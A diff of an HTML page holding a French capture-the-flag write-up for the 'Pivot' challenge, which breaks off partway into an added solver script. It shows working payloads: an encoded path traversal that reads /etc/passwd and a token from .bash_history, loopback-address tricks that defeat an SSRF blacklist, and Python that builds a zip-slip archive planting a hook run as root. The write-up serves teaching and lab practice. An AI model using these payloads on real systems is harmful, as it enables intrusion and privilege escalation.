@@ -79,9 +79,10 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>Pivot</h1>
-      <p class="article-deck">Path traversal encodé, SSRF sur 127.1 et zip-slip dans un hook : une chaîne complète du conteneur jusqu&#x27;au flag root.</p>
+      <p class="article-deck" data-lang-deck="fr">Path traversal encodé, SSRF sur 127.1 et zip-slip dans un hook : une chaîne complète du conteneur jusqu&#x27;au flag root.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>The challenge is tagged misc, of type docker, with the tags zip-slip, path-traversal and ssrf. We connect over TLS to a service that is nothing more than a small text menu:</p>
       <div class="article-meta">
-        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>7 min read</span>
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>11 min read</span>
         
         <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
       </div>
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#enonce">Énoncé</a></li><li><a href="#1-path-traversal-dans-read">1. Path traversal dans read</a><ul class="toc-list"><li><a href="#contournement-du-filtre">Contournement du filtre</a></li><li><a href="#lire-le-code-de-lapplication">Lire le code de l&rsquo;application</a></li></ul></li><li><a href="#2-decouverte-de-ladministration-locale">2. Découverte de l&rsquo;administration locale</a></li><li><a href="#3-ssrf-contourner-la-liste-noire-localhost-127001">3. SSRF : contourner la liste noire localhost / 127.0.0.1</a></li><li><a href="#4-zip-slip-et-hook-execute-en-root">4. Zip-slip et hook exécuté en root</a></li><li><a href="#flag">Flag</a></li><li><a href="#pourquoi-ca-marche-lecons">Pourquoi ça marche / leçons</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#le-filtre-de-read-et-son-ordre-malheureux">Le filtre de read et son ordre malheureux</a></li><li><a href="#lire-le-code-de-lapplication-et-le-demarrage-du-conteneur">Lire le code de l&rsquo;application et le démarrage du conteneur</a></li><li><a href="#contourner-la-liste-noire-du-ssrf">Contourner la liste noire du SSRF</a></li><li><a href="#zip-slip-et-hook-execute-en-root">Zip-slip et hook exécuté en root</a></li><li><a href="#le-script-complet">Le script complet</a></li><li><a href="#le-flag">Le flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-the-read-filter-and-its-unfortunate-ordering">The read filter and its unfortunate ordering</a></li><li><a href="#en-reading-the-app-code-and-the-container-startup">Reading the app code and the container startup</a></li><li><a href="#en-bypassing-the-ssrf-blacklist">Bypassing the SSRF blacklist</a></li><li><a href="#en-zip-slip-and-a-hook-executed-as-root">Zip-slip and a hook executed as root</a></li><li><a href="#en-the-full-script">The full script</a></li><li><a href="#en-the-flag">The flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#enonce">Énoncé</a></li><li><a href="#1-path-traversal-dans-read">1. Path traversal dans read</a><ul class="toc-list"><li><a href="#contournement-du-filtre">Contournement du filtre</a></li><li><a href="#lire-le-code-de-lapplication">Lire le code de l&rsquo;application</a></li></ul></li><li><a href="#2-decouverte-de-ladministration-locale">2. Découverte de l&rsquo;administration locale</a></li><li><a href="#3-ssrf-contourner-la-liste-noire-localhost-127001">3. SSRF : contourner la liste noire localhost / 127.0.0.1</a></li><li><a href="#4-zip-slip-et-hook-execute-en-root">4. Zip-slip et hook exécuté en root</a></li><li><a href="#flag">Flag</a></li><li><a href="#pourquoi-ca-marche-lecons">Pourquoi ça marche / leçons</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#le-filtre-de-read-et-son-ordre-malheureux">Le filtre de read et son ordre malheureux</a></li><li><a href="#lire-le-code-de-lapplication-et-le-demarrage-du-conteneur">Lire le code de l&rsquo;application et le démarrage du conteneur</a></li><li><a href="#contourner-la-liste-noire-du-ssrf">Contourner la liste noire du SSRF</a></li><li><a href="#zip-slip-et-hook-execute-en-root">Zip-slip et hook exécuté en root</a></li><li><a href="#le-script-complet">Le script complet</a></li><li><a href="#le-flag">Le flag</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-the-read-filter-and-its-unfortunate-ordering">The read filter and its unfortunate ordering</a></li><li><a href="#en-reading-the-app-code-and-the-container-startup">Reading the app code and the container startup</a></li><li><a href="#en-bypassing-the-ssrf-blacklist">Bypassing the SSRF blacklist</a></li><li><a href="#en-zip-slip-and-a-hook-executed-as-root">Zip-slip and a hook executed as root</a></li><li><a href="#en-the-full-script">The full script</a></li><li><a href="#en-the-flag">The flag</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,15 +111,13 @@
     <button class="flag-copy" type="button" data-copy="shellmates{r34d_f3tch_p1v0t_z1p_sl1p_r00t}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <h2 id="enonce">Énoncé</h2>
+      <div class="article-body" data-lang-body="fr">
 <blockquote>
-<p>You said you can hack into any system, right?<br>
+<p>You said you can hack into any system, right?
 Prove it.</p>
 <p><strong>Author:</strong> t4k1</p>
 </blockquote>
-<p>Catégorie <code>misc</code>, type <code>docker</code>, tags fournis par la plateforme : <code>zip-slip</code>, <code>path-traversal</code>, <code>ssrf</code>.</p>
-<p>Le service est un petit menu texte accessible en TLS :</p>
+<p>Le challenge est classé <code>misc</code>, de type <code>docker</code>, avec pour tags <code>zip-slip</code>, <code>path-traversal</code> et <code>ssrf</code>. On se connecte en TLS sur un service qui n&rsquo;est rien d&rsquo;autre qu&rsquo;un petit menu texte :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>+-------------+
 |  P I V O T  |
 +-------------+
@@ -128,33 +126,32 @@ commands:
   read &lt;path&gt;    read a file from files/
   fetch &lt;url&gt;    fetch a url
   exit</code></pre></div>
-<h2 id="1-path-traversal-dans-read">1. Path traversal dans <code>read</code></h2>
-<p>On devine très vite un premier filtre en testant :</p>
+<p>Deux fonctionnalités seulement, donc deux pistes à creuser. On va vite voir qu&rsquo;elles se combinent avec une boucle de sauvegarde qui tourne en root en arrière-plan.</p>
+<h2 id="le-filtre-de-read-et-son-ordre-malheureux">Le filtre de <code>read</code> et son ordre malheureux</h2>
+<p>Premiers essais pour sonder la commande <code>read</code> :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; read /etc/passwd
 [-] absolute paths are not allowed
 &gt; read ../etc/passwd
 [*] reading files/etc/passwd
 [-] not found</code></pre></div>
-<p><code>../</code> a été supprimé. Mais en lisant le code source de l&rsquo;application via une variante encodée, on comprend l&rsquo;ordre des opérations.</p>
-<h3 id="contournement-du-filtre">Contournement du filtre</h3>
-<p>Le code fait :</p>
+<p>Les chemins absolus sont refusés, et les <code>../</code> disparaissent du chemin — le message <code>files/etc/passwd</code> montre que la chaîne passée a été amputée. Sur le moment on pourrait croire le path traversal bloqué. En réussissant à lire le code source de l&rsquo;application via une variante encodée, on comprend pourquoi cette conclusion était prématurée :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">path</span> <span class="o">=</span> <span class="n">unquote</span><span class="p">(</span><span class="n">path</span><span class="o">.</span><span class="n">replace</span><span class="p">(</span><span class="s2">&quot;../&quot;</span><span class="p">,</span> <span class="s2">&quot;&quot;</span><span class="p">))</span>
 <span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="s2">&quot;/opt/app/files/&quot;</span> <span class="o">+</span> <span class="n">path</span><span class="p">,</span> <span class="s2">&quot;rb&quot;</span><span class="p">)</span> <span class="k">as</span> <span class="n">f</span><span class="p">:</span>
     <span class="o">...</span></code></pre></div>
-<p>Le <code>replace("../", "")</code> est appliqué <strong>avant</strong> <code>unquote()</code>. Il suffit donc d&rsquo;envoyer les <code>../</code> encodés en <code>%2e%2e%2f</code> ou plus simplement <code>..%2f</code> :</p>
+<p>Le <code>replace("../", "")</code> s&rsquo;applique <strong>avant</strong> le <code>unquote()</code>. Tout ce qu&rsquo;on envoie sous forme encodée échappe donc au filtre puis se retrouve décodé juste avant l&rsquo;ouverture du fichier. Il suffit d&rsquo;envoyer <code>..%2f</code> (ou <code>%2e%2e%2f</code>) :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; read ..%2f..%2f..%2fetc%2fpasswd
 [*] reading files/../../../etc/passwd
 root:x:0:0:root:/root:/bin/bash
 daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
 ...
 app:x:1002:1002::/opt/app:/usr/sbin/nologin</code></pre></div>
-<p>Comme le répertoire de travail est <code>/opt/app</code> et que le préfixe est <code>/opt/app/files/</code>, trois remontées (<code>../../../</code>) ramènent à la racine <code>/</code>.</p>
-<h3 id="lire-le-code-de-lapplication">Lire le code de l&rsquo;application</h3>
-<p>On lit <code>/proc/self/cmdline</code> pour connaître le script lancé :</p>
+<p>Le répertoire de travail est <code>/opt/app</code> et le préfixe utilisé est <code>/opt/app/files/</code>. Trois remontées <code>../../../</code> suffisent donc pour revenir à <code>/</code> et lire n&rsquo;importe quel fichier accessible au processus.</p>
+<h2 id="lire-le-code-de-lapplication-et-le-demarrage-du-conteneur">Lire le code de l&rsquo;application et le démarrage du conteneur</h2>
+<p>Pour savoir quel programme tourne, on lit <code>/proc/self/cmdline</code> par le même chemin :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; read ..%2f..%2f..%2fproc%2fself%2fcmdline
 [*] reading files/../../../proc/self/cmdline
 python3 /opt/app/app.py</code></pre></div>
-<p>Puis <code>/opt/app/app.py</code> :</p>
+<p>Puis <code>/opt/app/app.py</code>, qui contient notamment :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">BASE</span> <span class="o">=</span> <span class="s2">&quot;/opt/app/files/&quot;</span>
 <span class="o">...</span>
 <span class="k">def</span><span class="w"> </span><span class="nf">do_read</span><span class="p">(</span><span class="n">path</span><span class="p">):</span>
@@ -163,18 +160,15 @@ python3 /opt/app/app.py</code></pre></div>
         <span class="k">return</span>
     <span class="n">path</span> <span class="o">=</span> <span class="n">unquote</span><span class="p">(</span><span class="n">path</span><span class="o">.</span><span class="n">replace</span><span class="p">(</span><span class="s2">&quot;../&quot;</span><span class="p">,</span> <span class="s2">&quot;&quot;</span><span class="p">))</span>
     <span class="o">...</span></code></pre></div>
-<p>Le même fichier montre aussi <code>do_fetch()</code> :</p>
+<p>Le même fichier révèle la fonction <code>do_fetch()</code> :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">host</span> <span class="o">=</span> <span class="n">urlsplit</span><span class="p">(</span><span class="n">url</span><span class="p">)</span><span class="o">.</span><span class="n">hostname</span> <span class="ow">or</span> <span class="s2">&quot;&quot;</span>
 <span class="k">if</span> <span class="n">host</span> <span class="ow">in</span> <span class="p">(</span><span class="s2">&quot;localhost&quot;</span><span class="p">,</span> <span class="s2">&quot;127.0.0.1&quot;</span><span class="p">):</span>
     <span class="n">say</span><span class="p">(</span><span class="s2">&quot;[-] blocked: no localhost allowed&quot;</span><span class="p">)</span>
     <span class="k">return</span>
 <span class="n">p</span> <span class="o">=</span> <span class="n">subprocess</span><span class="o">.</span><span class="n">run</span><span class="p">([</span><span class="s2">&quot;curl&quot;</span><span class="p">,</span> <span class="s2">&quot;-sSi&quot;</span><span class="p">,</span> <span class="s2">&quot;--max-time&quot;</span><span class="p">,</span> <span class="s2">&quot;2&quot;</span><span class="p">,</span>
                     <span class="s2">&quot;--proto&quot;</span><span class="p">,</span> <span class="s2">&quot;=http,gopher&quot;</span><span class="p">,</span> <span class="s2">&quot;--url&quot;</span><span class="p">,</span> <span class="n">url</span><span class="p">],</span> <span class="o">...</span><span class="p">)</span></code></pre></div>
-<p>Le SSRF est donc protégé par une simple liste noire de deux chaînes exactes.</p>
-<h2 id="2-decouverte-de-ladministration-locale">2. Découverte de l&rsquo;administration locale</h2>
-<p>On lit <code>/entrypoint.sh</code> (lisible par tous) :</p>
+<p>Le SSRF est donc « protégé » par une liste noire de deux chaînes exactes uniquement. On garde ça de côté et on va voir ce que raconte le script de démarrage, lisible par tous dans <code>/entrypoint.sh</code> :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; read ..%2f..%2f..%2fentrypoint.sh</code></pre></div>
-<p>Le script de démarrage révèle toute l&rsquo;architecture :</p>
 <div class="code-block" data-lang="sh"><div class="code-head"><span class="code-lang">sh</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nv">TOKEN</span><span class="o">=</span><span class="k">$(</span>od<span class="w"> </span>-An<span class="w"> </span>-N16<span class="w"> </span>-tx1<span class="w"> </span>/dev/urandom<span class="w"> </span><span class="p">|</span><span class="w"> </span>tr<span class="w"> </span>-d<span class="w"> </span><span class="s1">&#39; \n&#39;</span><span class="k">)</span>
 <span class="nv">PORT</span><span class="o">=</span><span class="k">$((</span><span class="m">8000</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="k">$(</span>od<span class="w"> </span>-An<span class="w"> </span>-N2<span class="w"> </span>-tu2<span class="w"> </span>/dev/urandom<span class="w"> </span><span class="p">|</span><span class="w"> </span>tr<span class="w"> </span>-d<span class="w"> </span><span class="s1">&#39; &#39;</span><span class="k">)</span><span class="w"> </span><span class="o">%</span><span class="w"> </span><span class="m">1000</span><span class="k">))</span>
 
@@ -194,29 +188,18 @@ env<span class="w"> </span>-i<span class="w"> </span><span class="nv">PATH</span
 <span class="w">    </span>setpriv<span class="w"> </span>--reuid<span class="o">=</span>sysadmin<span class="w"> </span>--regid<span class="o">=</span>sysadmin<span class="w"> </span>--init-groups<span class="w"> </span><span class="se">\</span>
 <span class="w">    </span>python3<span class="w"> </span>-m<span class="w"> </span>uvicorn<span class="w"> </span>admin:app<span class="w"> </span>--app-dir<span class="w"> </span>/opt/admin<span class="w"> </span>--host<span class="w"> </span><span class="m">127</span>.0.0.1<span class="w"> </span>--port<span class="w"> </span><span class="nv">$PORT</span><span class="w"> </span>--log-level<span class="w"> </span>critical<span class="w"> </span><span class="p">&amp;</span>
 <span class="o">(</span><span class="k">while</span><span class="w"> </span>true<span class="p">;</span><span class="w"> </span><span class="k">do</span><span class="w"> </span>python3<span class="w"> </span>/opt/backup/restore.py<span class="w"> </span><span class="o">||</span><span class="w"> </span>true<span class="p">;</span><span class="w"> </span>sleep<span class="w"> </span><span class="m">15</span><span class="p">;</span><span class="w"> </span><span class="k">done</span><span class="o">)</span><span class="w"> </span><span class="p">&amp;</span></code></pre></div>
-<p>Trois informations cruciales :</p>
-<ol>
-<li>l&rsquo;admin panel écoute uniquement sur <code>127.0.0.1</code> sur un port aléatoire entre 8000 et 8999, en tant que <code>sysadmin</code> (uid 1001) ;</li>
-<li>son token est écrit dans <code>/home/sysadmin/.bash_history</code>, lisible par tous (<code>chmod 644</code>) ;</li>
-<li>une boucle <strong>root</strong> exécute <code>/opt/backup/restore.py</code> toutes les 15 secondes.</li>
-</ol>
-<p>On lit l&rsquo;historique :</p>
+<p>Trois informations essentielles se dégagent. D&rsquo;abord, un panneau d&rsquo;administration écoute uniquement sur <code>127.0.0.1</code>, sur un port aléatoire entre 8000 et 8999, sous l&rsquo;utilisateur <code>sysadmin</code> (uid 1001). Ensuite, son token est écrit dans <code>/home/sysadmin/.bash_history</code>, dont les permissions sont <code>644</code>, donc lisible par l&rsquo;utilisateur <code>app</code>. Enfin, une boucle tournant en <strong>root</strong> exécute <code>/opt/backup/restore.py</code> toutes les 15 secondes.</p>
+<p>On lit l&rsquo;historique pour récupérer le token :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; read ..%2f..%2f..%2fhome%2fsysadmin%2f.bash_history
 ...
 export ADMIN_TOKEN=...</code></pre></div>
-<p>Et on trouve le port d&rsquo;écoute dans <code>/proc/net/tcp</code> :</p>
+<p>Et on trouve le port effectif dans <code>/proc/net/tcp</code> :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; read ..%2f..%2f..%2fproc%2fnet%2ftcp
 ...
 1: 0100007F:2028 00000000:0000 0A ... uid 1001</code></pre></div>
-<p><code>0100007F</code> = <code>127.0.0.1</code> (little-endian) et <code>2028</code> en hexadécimal = <code>8232</code> en décimal. (Le port change à chaque instance ; dans une autre instance on a par exemple obtenu <code>0x1f4a</code> = 8010.)</p>
-<p>On pouvait aussi lire <code>/proc/&lt;pid&gt;/cmdline</code> pour voir <code>--port 8232</code>.</p>
-<h2 id="3-ssrf-contourner-la-liste-noire-localhost-127001">3. SSRF : contourner la liste noire <code>localhost</code> / <code>127.0.0.1</code></h2>
-<p>Le filtre compare exactement le hostname à <code>localhost</code> ou <code>127.0.0.1</code>. Or <code>curl</code> accepte de nombreuses écritures de l&rsquo;adresse loopback :</p>
-<ul>
-<li><code>127.1</code> (forme courte de <code>127.0.0.1</code>)</li>
-<li><code>0x7f000001</code></li>
-<li><code>2130706433</code> (entier décimal)</li>
-</ul>
+<p>La ligne en état <code>0A</code> (LISTEN) sur <code>0100007F</code> correspond à <code>127.0.0.1</code> en little-endian. Le port <code>2028</code> en hexadécimal vaut <code>8232</code> en décimal. Il change à chaque instance — sur une autre instance on a par exemple vu <code>0x1f4a</code>, soit 8010. On peut aussi confirmer via <code>/proc/&lt;pid&gt;/cmdline</code>, où apparaît <code>--port 8232</code>.</p>
+<h2 id="contourner-la-liste-noire-du-ssrf">Contourner la liste noire du SSRF</h2>
+<p>Le filtre compare le hostname à <code>localhost</code> ou <code>127.0.0.1</code>. Mais <code>curl</code> accepte plusieurs écritures de l&rsquo;adresse loopback qui ne correspondent pas à ces chaînes : <code>127.1</code> (forme courte), <code>0x7f000001</code> ou encore <code>2130706433</code> (entier décimal). Toutes pointent vers <code>127.0.0.1</code> tout en passant le filtre.</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; fetch http://127.1:8232/
 [*] fetching http://127.1:8232/
 HTTP/1.1 200 OK
@@ -224,16 +207,15 @@ server: uvicorn
 content-type: application/json
 
 {&quot;service&quot;:&quot;admin panel&quot;}</code></pre></div>
-<p>Aucune des trois variantes ne correspond aux chaînes bloquées, et pourtant toutes pointent vers <code>127.0.0.1</code>.</p>
-<p>On récupère alors la spécification OpenAPI :</p>
+<p>On récupère ensuite la spécification OpenAPI :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; fetch http://127.1:8232/openapi.json</code></pre></div>
-<p>L&rsquo;admin panel est une application FastAPI avec :</p>
+<p>L&rsquo;application est un service FastAPI avec :</p>
 <ul>
 <li><code>GET /</code> → <code>{"service":"admin panel"}</code></li>
 <li><code>GET /health</code></li>
 <li><code>GET /upload?token=&lt;ADMIN_TOKEN&gt;&amp;name=&lt;nom&gt;&amp;data=&lt;base64&gt;</code></li>
 </ul>
-<p>Le paramètre <code>token</code> est obligatoire et <code>data</code> doit être du base64 :</p>
+<p>Le paramètre <code>token</code> est obligatoire, et <code>data</code> doit être du base64 valide. On le vérifie facilement :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; fetch http://127.1:8232/upload?token=wrong&amp;name=x&amp;data=aGVsbG8=
 HTTP/1.1 403 Forbidden
 {&quot;detail&quot;:&quot;bad token&quot;}
@@ -241,7 +223,8 @@ HTTP/1.1 403 Forbidden
 &gt; fetch http://127.1:8232/upload?token=&lt;ADMIN_TOKEN&gt;&amp;name=x&amp;data=aGVsbG8=
 HTTP/1.1 400 Bad Request
 {&quot;detail&quot;:&quot;data must be base64&quot;}</code></pre></div>
-<h2 id="4-zip-slip-et-hook-execute-en-root">4. Zip-slip et hook exécuté en root</h2>
+<p>Le message <code>data must be base64</code> est un peu surprenant pour <code>aGVsbG8=</code> qui est du base64 valide ; le endpoint attend sans doute une archive ou un format plus précis, ce que confirme la lecture du script de restauration.</p>
+<h2 id="zip-slip-et-hook-execute-en-root">Zip-slip et hook exécuté en root</h2>
 <p>On lit <code>/opt/backup/restore.py</code> via le path traversal :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">INBOX</span> <span class="o">=</span> <span class="s2">&quot;/var/lib/backup/inbox&quot;</span>
 <span class="n">RESTORE</span> <span class="o">=</span> <span class="s2">&quot;/var/lib/backup/restore&quot;</span>
@@ -266,12 +249,8 @@ HTTP/1.1 400 Bad Request
     <span class="n">path</span> <span class="o">=</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">HOOKS</span><span class="p">,</span> <span class="n">hook</span><span class="p">)</span>
     <span class="k">if</span> <span class="n">hook</span><span class="o">.</span><span class="n">endswith</span><span class="p">(</span><span class="s2">&quot;.sh&quot;</span><span class="p">):</span>
         <span class="n">subprocess</span><span class="o">.</span><span class="n">run</span><span class="p">([</span><span class="s2">&quot;sh&quot;</span><span class="p">,</span> <span class="n">path</span><span class="p">],</span> <span class="o">...</span><span class="p">)</span></code></pre></div>
-<p>Deux vulnérabilités s&rsquo;enchaînent :</p>
-<ol>
-<li><strong>Zip-slip</strong> : <code>os.path.join(RESTORE, entry)</code> n&rsquo;est pas normalisé. Une entrée ZIP nommée <code>../hooks/pwn.sh</code> est extraite vers <code>/var/lib/backup/restore/../hooks/pwn.sh</code>, c&rsquo;est-à-dire <code>/var/lib/backup/hooks/pwn.sh</code>.</li>
-<li><strong>Exécution en root</strong> : juste après l&rsquo;extraction, <code>restore.py</code> exécute tous les fichiers <code>.sh</code> présents dans <code>/var/lib/backup/hooks</code>.</li>
-</ol>
-<p>On fabrique donc un ZIP contenant un script qui copie le flag root vers un fichier lisible par l&rsquo;utilisateur <code>app</code> :</p>
+<p>Deux faiblesses s&rsquo;enchaînent parfaitement. D&rsquo;une part, <code>os.path.join(RESTORE, entry)</code> n&rsquo;est pas normalisé : une entrée ZIP nommée <code>../hooks/pwn.sh</code> est extraite vers <code>/var/lib/backup/restore/../hooks/pwn.sh</code>, soit <code>/var/lib/backup/hooks/pwn.sh</code>. C&rsquo;est un classique zip-slip. D&rsquo;autre part, juste après l&rsquo;extraction, le script exécute en root tous les fichiers <code>.sh</code> présents dans <code>/var/lib/backup/hooks</code>.</p>
+<p>L&rsquo;exploitation consiste donc à construire un ZIP contenant un script qui copie le flag root vers un fichier lisible par l&rsquo;utilisateur <code>app</code> :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">hook</span> <span class="o">=</span> <span class="s2">&quot;&quot;&quot;#!/bin/sh</span>
 <span class="s2">cp /root/flag.txt /opt/app/files/agent_g_flag.txt 2&gt;/dev/null</span>
 <span class="s2">chmod 644 /opt/app/files/agent_g_flag.txt 2&gt;/dev/null</span>
@@ -281,33 +260,510 @@ HTTP/1.1 400 Bad Request
 <span class="k">with</span> <span class="n">zipfile</span><span class="o">.</span><span class="n">ZipFile</span><span class="p">(</span><span class="n">zbuf</span><span class="p">,</span> <span class="s2">&quot;w&quot;</span><span class="p">)</span> <span class="k">as</span> <span class="n">z</span><span class="p">:</span>
     <span class="n">z</span><span class="o">.</span><span class="n">writestr</span><span class="p">(</span><span class="s2">&quot;../hooks/agent_g_pwn.sh&quot;</span><span class="p">,</span> <span class="n">hook</span><span class="p">)</span>
 <span class="n">zip_b64</span> <span class="o">=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64encode</span><span class="p">(</span><span class="n">zbuf</span><span class="o">.</span><span class="n">getvalue</span><span class="p">())</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span></code></pre></div>
-<p>On envoie l&rsquo;archive via l&rsquo;admin panel (en passant par la SSRF <code>fetch</code>) :</p>
+<p>On envoie l&rsquo;archive via le panneau d&rsquo;administration, lui-même joint à travers la SSRF :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">params</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">urlencode</span><span class="p">({</span>
     <span class="s2">&quot;token&quot;</span><span class="p">:</span> <span class="n">ADMIN_TOKEN</span><span class="p">,</span>
     <span class="s2">&quot;name&quot;</span><span class="p">:</span> <span class="s2">&quot;agent_g.zip&quot;</span><span class="p">,</span>
     <span class="s2">&quot;data&quot;</span><span class="p">:</span> <span class="n">zip_b64</span><span class="p">,</span>
 <span class="p">})</span>
 <span class="n">c</span><span class="o">.</span><span class="n">cmd</span><span class="p">(</span><span class="s2">&quot;fetch http://127.1:</span><span class="si">%d</span><span class="s2">/upload?</span><span class="si">%s</span><span class="s2">&quot;</span> <span class="o">%</span> <span class="p">(</span><span class="n">admin_port</span><span class="p">,</span> <span class="n">params</span><span class="p">))</span></code></pre></div>
-<p>L&rsquo;admin panel répond :</p>
+<p>La réponse confirme l&rsquo;enregistrement :</p>
 <div class="code-block" data-lang="json"><div class="code-head"><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span><span class="nt">&quot;saved&quot;</span><span class="p">:</span><span class="s2">&quot;agent_g.zip&quot;</span><span class="p">,</span><span class="nt">&quot;note&quot;</span><span class="p">:</span><span class="s2">&quot;restored on the next backup run&quot;</span><span class="p">}</span></code></pre></div>
-<p>Il ne reste qu&rsquo;à attendre au maximum 15 secondes (le temps que la boucle root exécute <code>restore.py</code>), puis à relire le fichier copié :</p>
+<p>Il reste à attendre au plus 15 secondes, le temps que la boucle root passe dans <code>restore.py</code> et exécute le hook. On relit ensuite le fichier copié :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; read ..%2f..%2f..%2fopt%2fapp%2ffiles%2fagent_g_flag.txt
 
 == /root/flag.txt
 shellmates{r34d_f3tch_p1v0t_z1p_sl1p_r00t}</code></pre></div>
-<p>Le script complet et testé est dans <code>challenges/misc/pivot/solve.py</code> :</p>
+<h2 id="le-script-complet">Le script complet</h2>
+<p>Le solveur automatise toute la chaîne : connexion TLS, récupération du token dans l&rsquo;historique, recherche du port de l&rsquo;admin dans <code>/proc/net/tcp</code>, fabrication du ZIP zip-slip, envoi par le SSRF et relecture périodique du fichier exfiltré.</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="sd">Pivot (misc, id 98) — solveur automatique.</span>
+
+<span class="sd">Enchaînement :</span>
+<span class="sd">  1. Path traversal dans `read` : le filtre fait `path.replace(&quot;../&quot;, &quot;&quot;)` PUIS</span>
+<span class="sd">     `unquote(path)`. On envoie ..%2f..%2f..%2f... -&gt; après remplacement il ne</span>
+<span class="sd">     reste rien à supprimer, puis unquote transforme %2f en /, d&#39;où une remontée</span>
+<span class="sd">     de /opt/app/files/ vers /.</span>
+<span class="sd">  2. On lit /home/sysadmin/.bash_history (644) qui contient ADMIN_TOKEN=...</span>
